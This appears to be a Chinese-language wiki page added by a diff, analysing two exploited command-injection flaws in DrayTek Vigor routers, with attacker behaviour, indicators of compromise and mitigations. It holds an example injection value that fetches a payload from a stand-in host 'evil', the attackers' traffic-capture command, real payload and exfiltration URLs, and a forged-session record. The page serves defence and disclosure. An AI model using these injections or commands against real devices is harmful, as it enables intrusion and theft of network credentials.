@@ -1,0 +1,208 @@
+---
+title: DrayTek Vigor 企业级路由器/交换机双 0-day 命令注入漏洞深度分析
+description: 深度分析 DrayTek Vigor 企业级路由器/交换机两个在野 0-day 命令注入漏洞（keyPath 与 rtick）的成因、利用链、两个攻击团伙的实战行为（流量窃听、SSH
+  后门、Web Session 后门、系统账号创建）及完整 IoC 与缓解建议。
+category: program-analysis
+tags:
+- DrayTek
+- Vigor
+- 0-day
+- 命令注入
+- keyPath
+- rtick
+- 360 Netlab
+- IoT 安全
+- 在野利用
+- 威胁情报
+- 僵尸网络
+- 路由器漏洞
+- CPE 设备
+- 流量窃听
+- SSH 后门
+- Web Session 后门
+- 持久化
+date: '2020-02-10'
+updated: '2026-11-18'
+---
+
+## 概述
+
+2019 年 12 月 4 日起，360 Netlab 未知威胁检测系统持续监测到**两个独立攻击团伙**利用 DrayTek Vigor 企业级宽带 CPE 设备（路由器/交换机）的两个 0-day 命令注入漏洞实施在野攻击。攻击行为包括：窃听设备网络流量（FTP、SMTP、IMAP、POP3 端口）、开启 SSH 后门端口、植入永不过期的 Web Session 后门、创建系统级后门账号。
+
+2019 年 12 月 25 日，360 Netlab 通过 Twitter 披露攻击 IoC 特征并协助相关国家 CERT 应急处置。2020 年 2 月 10 日，厂商 DrayTek 发布安全公告并推出修复固件版本 **1.5.1**。
+
+> 原文来源：360 Netlab 博客《Two Zero-days Are Targeting DrayTek Broadband CPE Devices》  
+> 作者：马延龙、叶根深、刘宏达
+
+## 漏洞分析
+
+两个漏洞均位于 `/www/cgi-bin/mainfunction.cgi` 程序中，对应的 Web Server 为 `/usr/sbin/lighttpd`。360 Netlab 通过 **Firmware Total 系统** 进行固件级漏洞定位与模拟验证。
+
+### keyPath 命令注入（CVE 待分配）
+
+| 属性 | 详情 |
+|------|------|
+| **漏洞类型** | 未授权远程命令执行 |
+| **攻击向量** | 登录接口 `formLogin()` 处理 `keyPath` 参数 |
+| **根因** | `keyPath` 字段用于指定 RSA 私钥文件后缀，拼接路径 `/tmp/rsa/private_key_<keyPath>` 并拼接进 `openssl` 解密命令，缺乏对危险字符的完善过滤 |
+| **利用条件** | 无需认证，直接发送含恶意 `keyPath` 的登录请求 |
+| **修复方案** | v1.5.1 限定 `keyPath` 长度 ≤ 30，仅允许十六进制字符 |
+
+**利用链还原**  
+1. 前端使用 RSA 公钥加密用户名/密码，通过 `keyPath` 指定私钥后缀  
+2. `formLogin()` 检测 `keyPath` 非空 → 拼接私钥路径 `/tmp/rsa/private_key_<keyPath>`  
+3. 用户名/密码 Base64 解码写入 `/tmp/rsa/binary_login`  
+4. 拼接命令 `openssl rsautl -decrypt -inkey /tmp/rsa/private_key_<keyPath> -in /tmp/rsa/binary_login` 执行解密  
+5. 读取解密结果验证凭据  
+6. **注入点**：`keyPath` 可闭合命令注入任意 Shell 指令（如 `; wget http://evil/payload; `）
+
+### rtick 命令注入（CVE 待分配）
+
+| 属性 | 详情 |
+|------|------|
+| **漏洞类型** | 未授权远程命令执行 |
+| **攻击向量** | 获取验证码接口 `formCaptcha()` 处理 `rtick` 参数 |
+| **根因** | `rtick`（时间戳）未经过滤直接拼接进 `/usr/sbin/captcha` 程序调用，生成文件名 `<rtick>.gif` |
+| **利用条件** | 无需认证，访问验证码接口即可触发 |
+| **修复方案** | v1.5.1 限定 `rtick` 仅允许数字字符 `[0-9]` |
+
+**利用链还原**  
+1. 攻击者请求 `/cgi-bin/mainfunction.cgi?action=formCaptcha&rtick=<payload>`  
+2. `formCaptcha()` 直接拼接命令 `/usr/sbin/captcha <rtick>.gif`  
+3. **注入点**：`rtick` 可注入命令分隔符（`; `、`&& `、回车符等）执行任意指令
+
+## 在野攻击行为分析
+
+### 攻击者 A（利用 keyPath 漏洞）
+
+**核心目的**：长期窃听目标网络敏感流量（凭据、邮件、文件传输）。
+
+| 步骤 | 行为 | 细节 |
+|------|------|------|
+| 1 | 投递首阶段脚本 | `http://103.82.143.51:58172/vig/tcpst1` |
+| 2 | 投递后续脚本 | `http://103.82.143.51:58172/vi1` 、 `http://103.82.143.51:58172/vig/mailsend.sh1` |
+| 3 | 部署流量窃听 | 脚本 `/etc/mailsend.sh` 调用 `tcpdump` 监听**所有网卡**，抓取端口 **21 (FTP)、25 (SMTP)、143 (IMAP)、110 (POP3)** 流量 |
+| 4 | 抓包命令 | `/usr/sbin/tcpdump -i any -n -nn port 21 or port 25 or port 143 or port 110 -s 65535 -w /data/firewall.pcap &` |
+| 5 | 定时外传 | 每周一、三、五 00:00 通过 crontab 上传 `/data/firewall.pcap` 至 `https://103.82.143.51:58443/uploLSkciajUS.php` |
+
+> **关联背景**：此类流量窃听行为常见于针对企业网关的 **APT 级持久化攻击**，参考 [[360-netlab-fiber-router-zero-day-botnet-exploitation]] 中 Moobot/Gafgyt/Fbot 僵尸网络利用 GPON 路由器 0-day 的流量劫持手法。
+
+### 攻击者 B（利用 rtick 漏洞）
+
+**核心目的**：建立多层持久化访问通道（Web Session、SSH、系统账号）。
+
+| 行为 | 技术细节 |
+|------|----------|
+| **植入 Web Session 后门** | 向 `/var/session.json` 写入两组 `updatetime=0` 的会话记录，利用设备“Auto-Logout: Disable”机制实现**永不过期 Session**（除非设备重启） |
+| **开启 SSH 后门端口** | 在 TCP **22335** 与 **32459** 端口启动 SSH 服务，供远程登录 |
+| **创建系统后门账号** | 账号 `wuwuhanhan`，密码 `caonimuqin`，写入 `/etc/passwd` / `/etc/shadow` |
+
+> **技术细节补充**：Web Session 永不过期机制源于设备会话管理逻辑——当 `updatetime=0` 时对应“禁用自动登出”功能。此类**会话固定/会话劫持**技术在 IoT 设备中常见，参考 [[iot-firmware-backdoor-detection-analysis]] 中“隐藏管理界面/特定 URL 触发”后门类型。
+
+## Web Session 后门技术深度解析
+
+360 Netlab 通过分析攻击者 B 的在野 PoC 发现：
+
+- DrayTek Vigor 设备 Session 存储于 `/var/session.json`
+- 字段 `updatetime` 为 Unix 时间戳，正常会话定期更新该值
+- **当 `updatetime = 0` 时，前端逻辑判定为“Auto-Logout: Disable”**，会话永不超时
+- 攻击者直接写入伪造 Session 记录，无需破解现有会话 ID，实现**免密持久化登录**
+
+```json
+// 攻击者植入的 Session 记录示例
+{
+  "session_id": "<attacker_generated>",
+  "username": "admin",
+  "updatetime": 0,
+  "ip": "<attacker_ip>",
+  "user_agent": "<attacker_ua>"
+}
+```
+
+> **防御启示**：IoT 设备应避免在客户端可控字段中存储权限判定逻辑，会话有效性应完全由服务端签名/加密 Cookie 或服务端存储会话状态决定。参考 [[cookie-security-fundamentals]] 中“仅靠 Cookie 认证、HttpOnly 缺失、路径覆盖攻击”风险模型。
+
+## 攻击时间线
+
+| 时间 | 事件 |
+|------|------|
+| 2019-12-04 | 360 Netlab 首次捕获在野攻击流量 |
+| 2019-12-25 | 360 Netlab 披露 IoC、协助 CERT 应急 |
+| 2020-02-10 | DrayTek 发布安全公告与固件 v1.5.1 修复两漏洞 |
+
+## 受影响固件版本
+
+> 厂商公告未给出完整型号清单，建议**所有运行 v1.5.1 之前固件的 DrayTek Vigor 企业级路由器/交换机**均视为受影响，立即升级。
+
+## IoC 清单
+
+### 恶意下载 URL
+
+| URL | 用途 |
+|-----|------|
+| `http://103.82.143.51:58172/vig/tcpst1` | 攻击者 A 首阶段载荷 |
+| `http://103.82.143.51:58172/vi1` | 攻击者 A 二阶段载荷 |
+| `http://103.82.143.51:58172/vig/mailsend.sh1` | 攻击者 A 流量窃听脚本 |
+| `https://103.82.143.51:58443/LSOCAISJDANSB.php` | 攻击者 A 数据外传端点（备用） |
+| `https://103.82.143.51:58443/uploLSkciajUS.php` | 攻击者 A 数据外传端点（主用） |
+
+### 恶意 IP
+
+| IP | 角色 | 备注 |
+|----|------|------|
+| `103.82.143.51` | C2 / 载荷分发 / 数据外传 | 端口 58172 (HTTP)、58443 (HTTPS) |
+
+### 后门指标
+
+| 指标 | 判定方法 |
+|------|----------|
+| `tcpdump` 进程监听 21/25/143/110 端口 | `ps aux \| grep tcpdump`、`netstat -anp \| grep tcpdump` |
+| SSH 服务监听 22335 / 32459 端口 | `netstat -anp \| grep -E '22335|32459'` |
+| 系统存在账号 `wuwuhanhan` | `id wuwuhanhan`、`grep wuwuhanhan /etc/passwd` |
+| `/var/session.json` 含 `updatetime=0` 记录 | `cat /var/session.json \| grep updatetime` |
+
+### 文件哈希（MD5）
+
+> 原文未给出具体 MD5，建议对上述下载 URL 对应文件计算哈希后纳入威胁情报平台。
+
+## 缓解与处置建议
+
+1. **立即升级固件**至 **v1.5.1** 或更高版本（厂商官网下载）。
+2. **排查主机痕迹**：
+   - 检查是否存在 `tcpdump` 进程及 `/data/firewall.pcap` 文件
+   - 检查 SSH 非常用端口（22335、32459）监听情况
+   - 检查系统账号 `wuwuhanhan` 是否存在
+   - 检查 `/var/session.json` 是否含异常 `updatetime=0` 会话
+3. **网络层封锁**：在边界防火墙/IDS/IPS 封锁 `103.82.143.51` 及相关恶意 URL。
+4. **流量审计**：回溯网络流量日志，排查是否有向上述 IP/URL 的历史连接。
+5. **凭据轮换**：若设备曾被攻破，假设所有经过该设备的 FTP/SMTP/IMAP/POP3 凭据已泄露，强制全员修改密码。
+6. **加固配置**：
+   - 禁用 WAN 侧管理界面访问
+   - 启用 HTTPS 管理、修改默认端口
+   - 配置强密码、启用双因子认证（若支持）
+   - 定期导出配置备份离线保存
+
+> **最佳实践参考**：路由器/网关设备加固清单可参考 [[nginx-security-hardening-guide]]、[[apache-security-hardening-guide]] 中“非 root 运行、目录访问控制、日志审计、隐藏版本号”等通用原则；IoT 设备固件级后门检测流程参考 [[iot-firmware-backdoor-detection-analysis]]。
+
+## 交叉引用与延伸阅读
+
+- [[360-netlab-fiber-router-zero-day-botnet-exploitation]] — 360 Netlab 披露的光纤路由器 GPON 0-day 命令注入被僵尸网络利用分析，攻击面与利用后行为（下载脚本、开启后门、流量劫持）高度相似。
+- [[iot-firmware-backdoor-detection-analysis]] — IoT 固件后门四大典型模式（Telnet 隐匿、隐藏 Web 界面、特定 URL 触发、魔法包激活），本案中“Web Session 后门+SSH 后门+系统账号”属变种组合。
+- [[iot-reconnaissance-information-gathering]] — 攻击者在利用 0-day 前通常会通过 ZoomEye/FOFA/Shodan 进行资产测绘，建议结合资产测绘语法排查本组织暴露面。
+- [[supply-chain-attack-fundamentals]] — 网关设备属供应链核心节点，一旦失陷可横向渗透内网、窃听所有业务流量，风险放大效应显著。
+- [[vulnerability-mining-recon-aiqicha-fofa]] — 从企业工商信息到 FOFA 语法构造的漏洞挖掘侦察方法论，可用于自查同类设备资产。
+- [[cookie-security-fundamentals]] — Session 固定/会话劫持原理与防御体系，对理解本案 `updatetime=0` 绕过机制有参考价值。
+- [[backdoor-persistence-techniques]] — 系统梳理 WebShell、系统账号、计划任务、SSH 后门等持久化技术，本案覆盖其中三类。
+
+## 附录：厂商公告与致谢
+
+- DrayTek 官方安全公告（2020-02-10）：修复 `keyPath` 与 `rtick` 两处命令注入，发布固件 v1.5.1。
+- 360 Netlab 博客原文：https://blog.netlab.360.com/two-zero-days-are-targeting-draytek-broadband-cpe-devices/
+- Twitter 披露：[1] [2]（原文链接）
+
+---
+
+> **页面维护提示**：若后续分配 CVE 编号、厂商发布新版本、或出现新攻击变种，请及时更新“受影响固件版本”“IoC 清单”“缓解建议”章节，并在时间线追加记录。
+
+## 来源
+
+- [360-IoT安全-201908-202107_05](../sources/360-IoT安全-201908-202107_05.md)
